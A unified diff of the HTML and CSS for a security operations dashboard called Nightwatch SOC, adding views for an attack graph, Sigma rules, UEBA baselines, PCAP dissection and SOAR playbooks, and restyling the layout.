@@ -3,7 +3,7 @@
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width,initial-scale=1">
-  <title>Nightwatch SOC — AI SIEM &amp; Incident Response Platform</title>
+  <title>Nightwatch SOC v3 — Tier-3 AI SIEM, Sigma, UEBA, PCAP &amp; SOAR</title>
   <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.3/dist/chart.umd.min.js"></script>
   <style>
     :root {
@@ -32,13 +32,13 @@
       width: 256px;
       background: var(--bg-side);
       border-right: 1px solid var(--line);
-      padding: 20px 14px;
+      padding: 18px 13px;
       position: fixed;
       inset: 0 auto 0 0;
       overflow-y: auto;
       z-index: 20;
     }
-    .brand { display: flex; gap: 12px; align-items: center; margin: 0 8px 24px; }
+    .brand { display: flex; gap: 11px; align-items: center; margin: 0 8px 20px; }
     .brandmark {
       width: 34px; height: 34px;
       background: linear-gradient(135deg, var(--green), var(--amber));
@@ -47,15 +47,15 @@
       color: #08120e; font-weight: 900; font-size: 16px;
     }
     .brand strong { display: block; letter-spacing: .09em; font-size: 13.5px; }
-    .brand span { color: var(--muted); font-size: 10.5px; letter-spacing: .06em; }
+    .brand span { color: var(--muted); font-size: 10.5px; letter-spacing: .05em; }
     .nav-label {
       color: #779484; text-transform: uppercase;
-      font-size: 10px; letter-spacing: .14em; margin: 16px 10px 6px; font-weight: 700;
+      font-size: 10px; letter-spacing: .14em; margin: 13px 10px 5px; font-weight: 700;
     }
     .nav button {
       width: 100%; text-align: left; color: #c7d9ce;
-      background: none; border: 0; padding: 9.5px 11px; border-radius: 8px;
-      cursor: pointer; font-size: 13px; display: flex; align-items: center; gap: 8px;
+      background: none; border: 0; padding: 8.5px 11px; border-radius: 8px;
+      cursor: pointer; font-size: 12.8px; display: flex; align-items: center; gap: 8px;
       transition: background .15s, color .15s;
     }
     .nav button:hover { background: #183226; color: #fff; }
@@ -64,14 +64,14 @@
       box-shadow: inset 3px 0 0 var(--green); font-weight: 600;
     }
     .ai-badge-pill {
-      margin: 18px 8px 0;
-      padding: 10px 12px;
+      margin: 14px 6px 0;
+      padding: 10px 11px;
       border-radius: 9px;
       background: rgba(62, 224, 151, 0.08);
       border: 1px solid rgba(62, 224, 151, 0.25);
       font-size: 11px; color: var(--muted);
     }
-    .ai-badge-pill strong { display: block; color: var(--green); font-size: 11.5px; margin-bottom: 2px; }
+    .ai-badge-pill strong { display: block; color: var(--green); font-size: 11.2px; margin-bottom: 2px; }
     .content { flex: 1; min-width: 0; margin-left: 256px; }
     main { width: 100%; padding: 22px 26px 56px; }
     .top {
@@ -85,6 +85,14 @@
       border: 1px solid var(--line); background: var(--panel);
       color: #cde3d6; padding: 8px 12px; border-radius: 8px; font-size: 12px;
     }
+    .sse-live {
+      display: inline-flex; align-items: center; gap: 6px;
+      font-family: var(--mono); font-size: 11px;
+      padding: 6px 10px; border-radius: 999px;
+      background: rgba(62, 224, 151, 0.1); border: 1px solid rgba(62, 224, 151, 0.35); color: var(--green);
+    }
+    .sse-dot { width: 7px; height: 7px; border-radius: 50%; background: var(--green); animation: ping 1.6s infinite; }
+    @keyframes ping { 0%, 100% { opacity: 1; } 50% { opacity: 0.35; } }
     .btn {
       border: 0; background: var(--green); color: #07130d;
       padding: 8.5px 13px; border-radius: 7px; font-weight: 700;
@@ -92,6 +100,7 @@
     }
     .btn:hover { opacity: .9; }
     .btn.amber { background: var(--amber); color: #161004; }
+    .btn.danger { background: var(--red); color: #fff; }
     .btn.secondary {
       background: var(--panel2); border: 1px solid var(--line); color: var(--text);
     }
@@ -104,7 +113,7 @@
     .stat .label { color: var(--muted); font-size: 10.5px; text-transform: uppercase; letter-spacing: .07em; }
     .stat .number { font-size: 26px; font-weight: 800; margin-top: 10px; }
     .stat .delta { font-size: 11px; color: var(--green); margin-top: 2px; }
-    .danger { color: var(--red); }
+    .danger-txt { color: var(--red); }
     .warning { color: var(--amber); }
     .info { color: var(--blue); }
     .charts { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 13px; margin-top: 13px; }
@@ -138,7 +147,7 @@
     .ml-low { color: #76e7b2; background: #123326; border: 1px solid #1e5940; }
     .status { color: var(--green); background: #123326; }
     .status.Investigating { color: var(--amber); background: #362a13; }
-    .status.False\ Positive { color: var(--muted); background: #1f2e27; }
+    .status.Contained { color: var(--blue); background: #13283c; }
     .ip { color: var(--green); font-family: var(--mono); font-size: 12px; }
     .timeline { display: flex; gap: 0; margin-top: 18px; }
     .step {
@@ -158,7 +167,7 @@
       background: #0c1813; border: 1px solid var(--line); color: var(--text);
       padding: 9px 11px; border-radius: 7px; font-family: inherit; font-size: 13px;
     }
-    textarea { width: 100%; font-family: var(--mono); font-size: 12px; min-height: 165px; resize: vertical; }
+    textarea { width: 100%; font-family: var(--mono); font-size: 12px; min-height: 175px; resize: vertical; }
     .two-col { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
     .chip-row { display: flex; gap: 8px; flex-wrap: wrap; margin: 10px 0; }
     .chip-btn {
@@ -176,8 +185,13 @@
       display: flex; justify-content: space-between; align-items: center; gap: 10px; margin-top: 8px;
     }
     .cmd-box code { color: var(--green); word-break: break-all; }
-    .risk-bar { width: 100px; height: 7px; border-radius: 999px; background: #1d352a; overflow: hidden; display: inline-block; vertical-align: middle; margin-right: 6px; }
+    .risk-bar { width: 92px; height: 7px; border-radius: 999px; background: #1d352a; overflow: hidden; display: inline-block; vertical-align: middle; margin-right: 6px; }
     .risk-fill { height: 100%; border-radius: 999px; }
+    #graphCanvas {
+      width: 100%; height: 480px; display: block;
+      background: radial-gradient(circle at 50% 40%, #10241b 0%, #07110d 100%);
+      border: 1px solid var(--line); border-radius: 10px; cursor: crosshair;
+    }
     .modal-bg {
       position: fixed; inset: 0; background: rgba(4, 10, 7, 0.8);
       backdrop-filter: blur(4px); display: none; align-items: center;
@@ -186,7 +200,7 @@
     .modal-bg.open { display: flex; }
     .modal {
       background: var(--panel); border: 1px solid var(--green);
-      border-radius: 12px; max-width: 780px; width: 100%; max-height: 90vh;
+      border-radius: 12px; max-width: 820px; width: 100%; max-height: 90vh;
       overflow-y: auto; padding: 22px; box-shadow: 0 24px 60px rgba(0, 0, 0, .75);
     }
     .modal-head { display: flex; justify-content: space-between; align-items: flex-start; gap: 12px; border-bottom: 1px solid var(--line); padding-bottom: 12px; }
@@ -200,8 +214,7 @@
       padding: 14px; font-family: var(--mono); font-size: 12px; white-space: pre-wrap; max-height: 440px; overflow: auto;
     }
     @media(max-width: 1220px) {
-      .grid { grid-template-columns: repeat(3, 1fr); }
-      .charts { grid-template-columns: 1fr 1fr; }
+      .grid { grid-template-columns: repeat(3, minmax(0, 1fr)); }
       .lower, .two-col { grid-template-columns: 1fr; }
     }
     @media(max-width: 760px) {
@@ -223,18 +236,22 @@
       <div class="brandmark">N</div>
       <div>
         <strong>NIGHTWATCH SOC</strong>
-        <span>AI SIEM &amp; IR v2.0</span>
+        <span>TIER-3 AI SIEM v3.0</span>
       </div>
     </div>
     <nav class="nav">
-      <div class="nav-label">Monitor</div>
+      <div class="nav-label">Operations</div>
       <button class="active" data-view="dashboard">◈ <span>Overview</span></button>
-      <button data-view="alerts">△ <span>Alerts &amp; Triage</span></button>
-      <button data-view="events">≡ <span>Event Telemetry</span></button>
+      <button data-view="alerts">△ <span>Alerts &amp; SOAR</span></button>
+      <button data-view="graph">🕸 <span>Attack Graph</span></button>
+      <button data-view="events">≡ <span>Telemetry</span></button>
       <button data-view="incidents">⊙ <span>Incidents</span></button>
 
-      <div class="nav-label">AI &amp; Ingestion</div>
+      <div class="nav-label">Tier-3 Analytics &amp; Wire</div>
       <button data-view="copilot">🧠 <span>AI SOC Copilot</span></button>
+      <button data-view="sigma">📜 <span>Sigma Studio</span></button>
+      <button data-view="ueba">👤 <span>UEBA Baselines</span></button>
+      <button data-view="pcap">📡 <span>PCAP Wire &amp; SOAR</span></button>
       <button data-view="ingest">📥 <span>Live Host &amp; Logs</span></button>
 
       <div class="nav-label">Investigate</div>
@@ -243,13 +260,13 @@
       <button data-view="mitre">▦ <span>MITRE ATT&amp;CK</span></button>
       <button data-view="hosts">▣ <span>Host Risk</span></button>
 
-      <div class="nav-label">Manage</div>
+      <div class="nav-label">Governance</div>
       <button data-view="reports">▤ <span>IR Reports</span></button>
-      <button data-view="settings">⚙ <span>AI &amp; Engine Setup</span></button>
+      <button data-view="settings">⚙ <span>AI &amp; Engine</span></button>
     </nav>
     <div class="ai-badge-pill">
-      <strong id="ai-engine-label">IsolationForest + RAG Ready</strong>
-      <span id="ai-engine-sub">$0 Offline ML · Ollama / BYO Key</span>
+      <strong id="ai-engine-label">Tier-3 ML + Sigma + UEBA</strong>
+      <span id="ai-engine-sub">SSE Live · $0 Free Architecture</span>
     </div>
   </aside>
 
@@ -261,6 +278,7 @@
           <h1 id="title">Security Operations Overview</h1>
         </div>
         <div class="actions">
+          <span class="sse-live" id="sse-badge"><span class="sse-dot"></span> <span id="sse-text">Stream Init</span></span>
           <span class="pill" id="env-pill">● Connecting backend…</span>
           <button class="btn secondary" onclick="scanLiveHost()">⚡ Live Host Scan</button>
           <button class="btn amber" onclick="simulate('zero_day_ml')">🧠 Test Zero-Day ML</button>
@@ -271,9 +289,9 @@
       <!-- 1. DASHBOARD -->
       <section id="dashboard" class="view active">
         <div class="grid">
-          <div class="stat"><div class="label">Real Events</div><div class="number" id="events">—</div><div class="delta">SQLite / Live stream</div></div>
-          <div class="stat"><div class="label">Open Alerts</div><div class="number danger" id="alerts">—</div><div class="delta">Rule + ML detections</div></div>
-          <div class="stat"><div class="label">Critical</div><div class="number danger" id="critical">—</div></div>
+          <div class="stat"><div class="label">Real Events</div><div class="number" id="events">—</div><div class="delta">SQLite + SSE Live</div></div>
+          <div class="stat"><div class="label">Open Alerts</div><div class="number danger-txt" id="alerts">—</div><div class="delta">Rule + Sigma + ML</div></div>
+          <div class="stat"><div class="label">Critical</div><div class="number danger-txt" id="critical">—</div></div>
           <div class="stat"><div class="label">ML Outliers (&ge;70)</div><div class="number warning" id="anomalous">—</div><div class="delta" id="avg-ml">Avg ML: —</div></div>
           <div class="stat"><div class="label">Open Incidents</div><div class="number info" id="incidents">—</div></div>
           <div class="stat"><div class="label">Monitored Hosts</div><div class="number" id="hosts-count">—</div></div>
@@ -297,19 +315,19 @@
             </div>
           </div>
           <div class="panel">
-            <h2>Autonomous Response Kill-Chain</h2>
+            <h2>Autonomous Tier-3 Kill-Chain</h2>
             <div class="timeline">
-              <div class="step done">Ingest &amp; Parse</div>
-              <div class="step done">YAML + ML Score</div>
-              <div class="step done">MITRE RAG</div>
-              <div class="step">Containment</div>
-              <div class="step">Report</div>
+              <div class="step done">PCAP / Host</div>
+              <div class="step done">Sigma + ML</div>
+              <div class="step done">UEBA + RAG</div>
+              <div class="step done">Attack Graph</div>
+              <div class="step">SOAR Audit</div>
             </div>
-            <p style="color:var(--muted);margin-top:18px">Every ingested log is scored by both deterministic <b>YAML correlation rules</b> and the unsupervised <b>IsolationForest anomaly detector</b> without paid APIs.</p>
+            <p style="color:var(--muted);margin-top:18px">Every event flows through <b>YAML + Sigma AST Rules</b>, <b>IsolationForest ML</b>, and <b>UEBA Z-Score Baselines</b> over live SSE streaming.</p>
             <div class="chip-row">
-              <button class="btn secondary sm" onclick="show('copilot')">🧠 Open AI Threat Hunter</button>
-              <button class="btn secondary sm" onclick="show('ingest')">📥 Paste Real Logs</button>
-              <button class="btn secondary sm" onclick="show('reports')">▤ Export IR Report</button>
+              <button class="btn secondary sm" onclick="show('graph')">🕸 Kill-Chain Graph</button>
+              <button class="btn secondary sm" onclick="show('sigma')">📜 Sigma Studio</button>
+              <button class="btn secondary sm" onclick="show('pcap')">📡 Dissect .PCAP</button>
             </div>
           </div>
         </div>
@@ -318,7 +336,7 @@
       <!-- 2. ALERTS -->
       <section id="alerts" class="view">
         <div class="panel">
-          <h2>Security Alerts <small>Filter, update workflow status, or launch AI Playbook Triage</small></h2>
+          <h2>Security Alerts &amp; SOAR Triage</h2>
           <div class="toolbar">
             <input placeholder="Search IP, user, detection, evidence…" oninput="filterTable(this,'alerts-table')">
             <select onchange="filterTable(this,'alerts-table')">
@@ -327,82 +345,175 @@
           </div>
           <div class="tablewrap">
             <table>
-              <thead><tr><th>Severity</th><th>Detection</th><th>MITRE</th><th>ML Risk</th><th>Source / User</th><th>Host</th><th>Status</th><th>AI Action</th></tr></thead>
+              <thead><tr><th>Severity</th><th>Detection</th><th>MITRE</th><th>ML</th><th>Source / User</th><th>Host</th><th>Status</th><th>Actions</th></tr></thead>
               <tbody id="alerts-table"></tbody>
             </table>
           </div>
         </div>
       </section>
 
-      <!-- 3. EVENTS -->
+      <!-- 3. ATTACK GRAPH -->
+      <section id="graph" class="view">
+        <div class="panel">
+          <h2>🕸 Kill-Chain Blast Radius Graph <small id="graph-stats">IP → Identity → Host → MITRE Technique</small>
+            <button class="btn secondary sm" onclick="loadGraph()">↻ Refresh Graph</button>
+          </h2>
+          <canvas id="graphCanvas" width="1080" height="480"></canvas>
+          <div class="ai-box" id="graph-inspector">Hover or click any node in the kill-chain graph to inspect lateral blast radius, IOC reputation, and risk weight.</div>
+        </div>
+      </section>
+
+      <!-- 4. EVENTS -->
       <section id="events" class="view">
         <div class="panel">
-          <h2>Normalized Telemetry Events <small>ECS fields + IsolationForest ML risk &amp; source attribution</small></h2>
+          <h2>Normalized Event Telemetry</h2>
           <div class="toolbar">
             <input placeholder="Filter IP, user, host, message…" oninput="loadEvents(this.value)">
           </div>
           <div class="tablewrap">
             <table>
-              <thead><tr><th>Time</th><th>Type</th><th>Source</th><th>ML Score</th><th>Src IP</th><th>User</th><th>Host</th><th>Message</th></tr></thead>
+              <thead><tr><th>Time</th><th>Type</th><th>Collector</th><th>ML</th><th>Src IP</th><th>User</th><th>Host</th><th>Message</th></tr></thead>
               <tbody id="events-table"></tbody>
             </table>
           </div>
         </div>
       </section>
 
-      <!-- 4. INCIDENTS -->
+      <!-- 5. INCIDENTS -->
       <section id="incidents" class="view">
         <div class="panel">
-          <h2>Incident Queue <button class="btn sm" onclick="createIncident()">＋ New Incident</button></h2>
+          <h2>Incident Management Queue <button class="btn sm" onclick="createIncident()">＋ New Incident</button></h2>
           <div class="tablewrap">
             <table>
-              <thead><tr><th>Incident</th><th>Severity</th><th>Status</th><th>Detection Source</th><th>Host</th><th>Source IP</th><th>Actions</th></tr></thead>
+              <thead><tr><th>Incident</th><th>Severity</th><th>Status</th><th>Source</th><th>Host</th><th>Attacker IP</th><th>Update</th></tr></thead>
               <tbody id="incident-table"></tbody>
             </table>
           </div>
         </div>
       </section>
 
-      <!-- 5. AI SOC COPILOT -->
+      <!-- 6. AI COPILOT -->
       <section id="copilot" class="view">
         <div class="two-col">
           <div class="panel">
-            <h2>🧠 Autonomous AI SOC Copilot <small>Grounded in live telemetry + TF-IDF MITRE RAG</small></h2>
+            <h2>🧠 Autonomous AI SOC Copilot <small>SQLite Grounded + MITRE TF-IDF RAG</small></h2>
             <div class="chip-row">
-              <button class="chip-btn" onclick="askPreset('Show critical alerts and highest risk IPs')">Critical threats summary</button>
-              <button class="chip-btn" onclick="askPreset('Analyze anomalous ML high entropy events')">High-entropy ML outliers</button>
-              <button class="chip-btn" onclick="askPreset('Investigate T1059.001 PowerShell activity')">PowerShell kill-chain</button>
-              <button class="chip-btn" onclick="askPreset('Investigate 185.220.101.4 SQL injection and C2')">Hunt IP 185.220.101.4</button>
+              <button class="chip-btn" onclick="askPreset('Analyze critical threats on WS-042 and top IPs')">Critical WS-042 Hunt</button>
+              <button class="chip-btn" onclick="askPreset('Analyze anomalous ML high entropy events')">High-Entropy ML Outliers</button>
+              <button class="chip-btn" onclick="askPreset('Investigate T1059.001 PowerShell activity')">PowerShell Kill-Chain</button>
+              <button class="chip-btn" onclick="askPreset('Investigate 185.220.101.4 SQL injection')">Hunt 185.220.101.4</button>
             </div>
             <div class="toolbar" style="margin-top:8px">
-              <input id="copilot-q" style="flex:1;min-width:220px" placeholder="Ask in natural language (e.g. 'Which hosts have critical alerts or brute force?')" onkeydown="if(event.key==='Enter')askCopilot()">
+              <input id="copilot-q" style="flex:1;min-width:220px" placeholder="Ask natural-language threat hunting question…" onkeydown="if(event.key==='Enter')askCopilot()">
               <button class="btn" onclick="askCopilot()">Ask Copilot →</button>
             </div>
-            <div class="ai-box" id="copilot-answer">
-              Ask a security question above or pick a quick threat-hunting prompt. Queries execute safely against local telemetry + TF-IDF MITRE playbooks (or your free Ollama / Groq / Gemini key if enabled in Settings).
-            </div>
+            <div class="ai-box" id="copilot-answer">Ask a question above to query SQLite telemetry &amp; rank MITRE RAG playbooks.</div>
           </div>
           <div class="panel">
-            <h2>Grounded Evidence &amp; MITRE Playbooks <small id="copilot-backend-tag">Engine: idle</small></h2>
-            <div id="copilot-evidence" class="ai-box" style="margin-top:0">
-              Matching alerts, correlated events, and NIST containment recommendations will appear here.
+            <h2>Grounded Evidence &amp; MITRE Playbooks <small id="copilot-backend-tag">Engine: ready</small></h2>
+            <div id="copilot-evidence" class="ai-box" style="margin-top:0">Matching alerts &amp; MITRE guidance appear here.</div>
+          </div>
+        </div>
+      </section>
+
+      <!-- 7. SIGMA STUDIO -->
+      <section id="sigma" class="view">
+        <div class="two-col">
+          <div class="panel">
+            <h2>📜 Sigma Rule Compiler &amp; Threat Hunter <small>Compiles Sigma YAML → Parameterized SQLite Query</small></h2>
+            <div class="chip-row" id="sigma-preset-chips"></div>
+            <textarea id="sigma-yaml-editor"></textarea>
+            <div class="toolbar" style="margin-top:10px">
+              <button class="btn" onclick="compileSigmaRuleUI()">⚡ Compile Sigma &amp; Run Hunt →</button>
+            </div>
+            <div class="ai-box" id="sigma-sql-preview">Compiled parameterized SQL `WHERE` clause and MITRE tags will appear here.</div>
+          </div>
+          <div class="panel">
+            <h2>Sigma Threat Hunt Matches <small id="sigma-match-count">0 matches</small></h2>
+            <div class="tablewrap">
+              <table>
+                <thead><tr><th>Time</th><th>Type</th><th>Src IP</th><th>Host</th><th>ML</th><th>Message</th></tr></thead>
+                <tbody id="sigma-matches-table"></tbody>
+              </table>
             </div>
           </div>
         </div>
       </section>
 
-      <!-- 6. LIVE COLLECTOR & RAW LOG INGESTION -->
+      <!-- 8. UEBA -->
+      <section id="ueba" class="view">
+        <div class="panel">
+          <h2>👤 UEBA User Behavioral Baselines &amp; Z-Score Drift <small id="ueba-summary"></small></h2>
+          <div class="tablewrap">
+            <table>
+              <thead><tr><th>User</th><th>Events</th><th>Peer Z-Score</th><th>Off-Hours</th><th>Fail Rate</th><th>Avg ML</th><th>UEBA Risk</th><th>Status</th><th>Behavioral Drivers</th></tr></thead>
+              <tbody id="ueba-users-table"></tbody>
+            </table>
+          </div>
+        </div>
+        <div class="panel" style="margin-top:14px">
+          <h2>🖥 Entity Host Behavioral Baselines</h2>
+          <div class="tablewrap">
+            <table>
+              <thead><tr><th>Host</th><th>Events</th><th>Active Alerts</th><th>External IPs</th><th>Avg ML</th><th>UEBA Risk</th><th>Status</th><th>Drivers</th></tr></thead>
+              <tbody id="ueba-hosts-table"></tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- 9. PCAP WIRE & SOAR -->
+      <section id="pcap" class="view">
+        <div class="two-col">
+          <div class="panel">
+            <h2>📡 Binary `.pcap` Wire Dissector <small>Ethernet · IPv4 · TCP/SYN · UDP · DNS Tunneling · HTTP</small></h2>
+            <div class="toolbar">
+              <input type="file" id="pcap-file-input" accept=".pcap">
+              <button class="btn" onclick="analyzeUploadedPcap()">Dissect Uploaded .pcap</button>
+              <button class="btn amber" onclick="analyzeSamplePcap()">⚡ Dissect Sample Attack .pcap</button>
+            </div>
+            <div id="pcap-findings-box" class="ai-box">Upload any standard `.pcap` file or click <b>Dissect Sample Attack .pcap</b> to parse raw binary wire packets, detect SYN scans &amp; DNS tunneling entropy, and ingest alerts.</div>
+            <div class="tablewrap" style="margin-top:12px;max-height:270px;overflow:auto">
+              <table>
+                <thead><tr><th>Proto</th><th>Source</th><th>Destination</th><th>Len</th><th>Wire Summary</th></tr></thead>
+                <tbody id="pcap-packets-table"></tbody>
+              </table>
+            </div>
+          </div>
+          <div class="panel">
+            <h2>🛡 Autonomous SOAR Playbooks &amp; SHA-256 Audit Chain</h2>
+            <div class="toolbar">
+              <select id="soar-pb-select">
+                <option value="block_ip_perimeter">Block Offending IP on Perimeter Firewall</option>
+                <option value="isolate_compromised_host">Isolate Compromised Host</option>
+                <option value="revoke_user_sessions">Revoke User Sessions &amp; Lock Account</option>
+              </select>
+              <input id="soar-target-input" placeholder="Target IP, Host, or User (e.g. 185.220.101.4)">
+              <button class="btn danger" onclick="runSoarAction()">Execute SOAR Playbook</button>
+            </div>
+            <div id="soar-last-box" class="ai-box" style="margin-bottom:10px">SOAR executions generate concrete OS/firewall commands and append a SHA-256 hash-chained audit entry below.</div>
+            <div class="tablewrap" style="max-height:280px;overflow:auto">
+              <table>
+                <thead><tr><th>Action ID</th><th>Playbook</th><th>Target</th><th>Changes</th><th>SHA-256 Chain</th></tr></thead>
+                <tbody id="soar-audit-table"></tbody>
+              </table>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- 10. LIVE COLLECTOR & LOGS -->
       <section id="ingest" class="view">
         <div class="two-col">
           <div class="panel">
-            <h2>📥 Multi-Format Raw Log Ingestion <small>SSH / Apache-Nginx / JSON / PowerShell / Firewall</small></h2>
+            <h2>📥 Multi-Format Raw Log Ingestion</h2>
             <div class="chip-row">
-              <button class="chip-btn" onclick="fillSampleLog('ssh')">Sample SSH Brute Force</button>
-              <button class="chip-btn" onclick="fillSampleLog('nginx')">Sample Nginx SQLi</button>
-              <button class="chip-btn" onclick="fillSampleLog('ps')">Sample Encoded PowerShell</button>
-              <button class="chip-btn" onclick="fillSampleLog('exfil')">Sample Insider Exfil</button>
+              <button class="chip-btn" onclick="fillSampleLog('ssh')">SSH Brute Force</button>
+              <button class="chip-btn" onclick="fillSampleLog('nginx')">Nginx SQLi</button>
+              <button class="chip-btn" onclick="fillSampleLog('ps')">Encoded PowerShell</button>
+              <button class="chip-btn" onclick="fillSampleLog('cred')">LSASS Credential Dump</button>
             </div>
-            <textarea id="raw-logs-input" placeholder="Paste real log lines or load a file below..."></textarea>
+            <textarea id="raw-logs-input" placeholder="Paste SSH auth.log, Apache/Nginx, Firewall, PowerShell, or JSON logs…"></textarea>
             <div class="toolbar" style="margin-top:10px">
               <input type="file" id="log-file-input" accept=".log,.txt,.json,.csv" onchange="loadLogFile(this)">
               <button class="btn" onclick="submitRawLogs()">Parse, Detect &amp; ML Score →</button>
@@ -410,24 +521,22 @@
             <div id="ingest-result" class="ai-box" style="display:none"></div>
           </div>
           <div class="panel">
-            <h2>⚡ Live Machine Telemetry Collector (`psutil`) <small>Local Backend Mode</small></h2>
-            <p style="color:var(--muted)">Runs a safe, read-only `psutil` scan of active TCP sockets, listening ports, LOLBin processes, and host OS logs on the machine hosting Nightwatch SOC.</p>
+            <h2>⚡ Live Machine Telemetry Collector (`psutil`)</h2>
+            <p style="color:var(--muted)">Captures real TCP sockets, listening ports, active processes, and OS logs on the machine running Flask (`python app.py`).</p>
             <div class="chip-row">
-              <button class="btn" onclick="scanLiveHost()">Run Live Host Scan Now</button>
-              <button class="btn secondary" onclick="simulate('powershell')">Simulate PowerShell Cradle</button>
-              <button class="btn secondary" onclick="simulate('insider_exfil')">Simulate Insider Payroll Exfil</button>
+              <button class="btn" onclick="scanLiveHost()">Run Live Host Scan</button>
+              <button class="btn secondary" onclick="simulate('powershell')">Simulate PowerShell</button>
+              <button class="btn secondary" onclick="simulate('cred_dump')">Simulate LSASS Dump</button>
             </div>
-            <div id="host-scan-box" class="ai-box">
-              Click <b>Run Live Host Scan Now</b> to ingest live local sockets &amp; process telemetry into the SIEM pipeline.
-            </div>
+            <div id="host-scan-box" class="ai-box">Click <b>Run Live Host Scan</b> to ingest real machine sockets &amp; processes.</div>
           </div>
         </div>
       </section>
 
-      <!-- 7. DETECTION RULES -->
+      <!-- 11. RULES -->
       <section id="rules" class="view">
         <div class="panel">
-          <h2>Detection-as-Code Coverage <small>YAML Rules + Correlation + IsolationForest</small></h2>
+          <h2>Detection Rules Coverage <small>YAML + Sigma + IsolationForest + UEBA</small></h2>
           <div class="tablewrap">
             <table>
               <thead><tr><th>Rule ID</th><th>Detection</th><th>Severity</th><th>MITRE</th><th>Description</th><th>State</th></tr></thead>
@@ -437,10 +546,10 @@
         </div>
       </section>
 
-      <!-- 8. THREAT INTEL -->
+      <!-- 12. INTEL -->
       <section id="intel" class="view">
         <div class="panel">
-          <h2>Threat Intelligence &amp; Zero-Cost Enrichment <small>RFC1918 Classifier + Free Abuse.ch URLhaus &amp; ip-api Geo/ASN</small></h2>
+          <h2>Threat Intelligence &amp; Zero-Cost Enrichment</h2>
           <div class="toolbar">
             <input placeholder="Filter stored IOCs…" oninput="loadIntel(this.value)">
             <input id="enrich-ioc-input" style="min-width:240px" placeholder="Enrich IP or Domain (e.g. 45.155.205.233)">
@@ -455,10 +564,10 @@
         </div>
       </section>
 
-      <!-- 9. MITRE ATT&CK -->
+      <!-- 13. MITRE -->
       <section id="mitre" class="view">
         <div class="panel">
-          <h2>MITRE ATT&amp;CK Technique Coverage</h2>
+          <h2>MITRE ATT&amp;CK Technique Matrix</h2>
           <div class="tablewrap">
             <table>
               <thead><tr><th>Technique ID</th><th>Technique</th><th>Detections</th><th>Related Alerts</th></tr></thead>
@@ -468,39 +577,39 @@
         </div>
       </section>
 
-      <!-- 10. HOSTS -->
+      <!-- 14. HOSTS -->
       <section id="hosts" class="view">
         <div class="panel">
-          <h2>Monitored Host Risk Inventory <small>Aggregated live from SQLite Events, Alerts &amp; ML Scores</small></h2>
+          <h2>Monitored Host Risk Inventory</h2>
           <div class="tablewrap">
             <table>
-              <thead><tr><th>Hostname</th><th>Events</th><th>Active Alerts</th><th>Critical</th><th>Max ML Score</th><th>Composite Risk</th><th>Status</th><th>Last Seen</th></tr></thead>
+              <thead><tr><th>Hostname</th><th>Events</th><th>Active Alerts</th><th>Critical</th><th>Max ML</th><th>Composite Risk</th><th>Status</th><th>Last Seen</th></tr></thead>
               <tbody id="hosts-table"></tbody>
             </table>
           </div>
         </div>
       </section>
 
-      <!-- 11. REPORTS -->
+      <!-- 15. REPORTS -->
       <section id="reports" class="view">
         <div class="panel">
-          <h2>Incident Response Report Builder
+          <h2>Incident Response &amp; SOAR Audit Report
             <span style="display:flex;gap:8px">
-              <button class="btn sm" onclick="downloadReport('md')">⬇ Download Markdown</button>
-              <button class="btn secondary sm" onclick="downloadReport('json')">⬇ Export JSON</button>
-              <button class="btn secondary sm" onclick="window.print()">🖨 Print View</button>
+              <button class="btn sm" onclick="downloadReport('md')">⬇ Markdown</button>
+              <button class="btn secondary sm" onclick="downloadReport('json')">⬇ JSON</button>
+              <button class="btn secondary sm" onclick="window.print()">🖨 Print</button>
             </span>
           </h2>
-          <pre id="report-preview" class="report-preview">Loading live SIEM Markdown report…</pre>
+          <pre id="report-preview" class="report-preview">Loading report…</pre>
         </div>
       </section>
 
-      <!-- 12. SETTINGS -->
+      <!-- 16. SETTINGS -->
       <section id="settings" class="view">
         <div class="two-col">
           <div class="panel">
             <h2>⚙ AI Backend Configuration ($0 Free Options)</h2>
-            <p style="color:var(--muted)">Built-in <b>IsolationForest ML + TF-IDF MITRE RAG</b> always works locally with zero API keys. Optionally connect your local Ollama or free-tier BYO key for generative executive summaries (keys stay strictly in browser <code>sessionStorage</code>):</p>
+            <p style="color:var(--muted)">Built-in <b>IsolationForest ML + TF-IDF MITRE RAG</b> always works offline ($0). Optionally enable Local Ollama or session-only BYO free Groq/Gemini key:</p>
             <div class="toolbar">
               <select id="ai-backend-select" onchange="saveAiPrefs()">
                 <option value="auto">Auto (Local Ollama if running → Local ML + RAG)</option>
@@ -511,16 +620,16 @@
               </select>
             </div>
             <div class="toolbar">
-              <input id="ai-model-input" placeholder="Optional model (e.g. llama3.2, llama-3.1-8b-instant)" onchange="saveAiPrefs()">
-              <input id="ai-key-input" type="password" placeholder="Optional free BYO API key (session only)" onchange="saveAiPrefs()">
+              <input id="ai-model-input" placeholder="Optional model (e.g. llama3.2)" onchange="saveAiPrefs()">
+              <input id="ai-key-input" type="password" placeholder="Session-only free BYO key" onchange="saveAiPrefs()">
             </div>
             <div class="chip-row">
-              <button class="btn" onclick="retrainMl()">↻ Retrain IsolationForest on DB</button>
+              <button class="btn" onclick="retrainMl()">↻ Retrain IsolationForest</button>
               <button class="btn secondary" onclick="refreshAiStatus()">Check Engine Status</button>
             </div>
           </div>
           <div class="panel">
-            <h2>Active AI &amp; Detection Engine Status</h2>
+            <h2>Active Tier-3 Engine Telemetry</h2>
             <pre id="ai-status-json" class="report-preview">Checking engine…</pre>
           </div>
         </div>
@@ -529,17 +638,17 @@
   </div>
 </div>
 
-<!-- AI TRIAGE MODAL -->
+<!-- AI TRIAGE + SOAR MODAL -->
 <div class="modal-bg" id="triageModal" onclick="if(event.target===this)closeTriage()">
   <div class="modal">
     <div class="modal-head">
       <div>
         <div class="crumb" id="triage-meta">ALERT TRIAGE</div>
-        <h2 style="margin:4px 0 0" id="triage-title">AI Incident Triage</h2>
+        <h2 style="margin:4px 0 0" id="triage-title">AI Investigation</h2>
       </div>
       <button class="btn secondary sm" onclick="closeTriage()">✕ Close</button>
     </div>
-    <div id="triage-body" style="margin-top:14px">Loading AI Triage…</div>
+    <div id="triage-body" style="margin-top:14px">Running AI Triage…</div>
   </div>
 </div>
 
@@ -578,7 +687,6 @@ function getAiPrefs() {
 let isLiveDemo = false;
 const nowIso = (minsAgo = 0) => new Date(Date.now() - minsAgo * 60000).toISOString();
